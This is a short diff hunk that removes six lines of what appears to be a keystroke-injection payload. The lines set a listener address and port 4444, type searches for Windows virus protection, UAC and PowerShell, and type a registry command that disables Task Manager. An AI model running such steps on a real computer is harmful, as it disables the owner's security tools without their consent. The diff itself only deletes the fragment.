@@ -1,6 +1,0 @@
-DEFINE ADDRESS '0.0.0.0'
-DEFINE PORT 4444
-STRING virus protection
-STRING uac
-STRING windows powershell
-STRING Set-ItemProperty -Path HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\System -Name DisableTaskMgr -Value 1
